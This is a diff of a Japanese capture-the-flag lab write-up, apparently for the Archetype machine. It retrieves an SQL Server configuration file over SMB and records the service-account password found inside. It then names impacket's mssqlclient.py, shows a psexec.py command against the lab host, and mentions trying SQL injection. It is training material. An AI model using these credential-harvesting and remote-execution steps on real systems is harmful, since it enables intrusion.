@@ -110,14 +110,37 @@ smb: \> get prod.dtsConfig
     <Configuration ConfiguredType="Property" Path="\Package.Connections[Destination].Properties[ConnectionString]" ValueType="String">
         <ConfiguredValue>Data Source=.;Password=M3g4c0rp123;User ID=ARCHETYPE\sql_svc;Initial Catalog=Catalog;Provider=SQLNCLI10.1;Persist Security Info=True;Auto Translate=False;</ConfiguredValue>
     </Configuration>
-</DTSConfiguration>                                                ```                                                                                                                                     
-#impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
+</DTSConfiguration> 
+```                                                                                                                                     
+
+prod.dtsConfig を見てみると、ID/Passwordが記載されていた。
+```UserID=ARCHETYPE\sql_svc, Password=M3g4c0rp123```
+
+このファイルは、MicrosoftのSQL Serverの設定ファイルらしい。
+#ポート1433 のサービスで使えそうだ。
+
+## Connect to SQL Server
+
+#impacket [github](https://github.com/SecureAuthCorp/impacket/tree/impacket_0_9_24/examples) というpythonライブラリに、mssqlclient.pyというモノがある。
 
 
 ```text
 ┌──(kali㉿kali)-[~/tool/impacket]
 └─$ psexec.py administrator:@10.129.59.146
 ```
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
 ```text
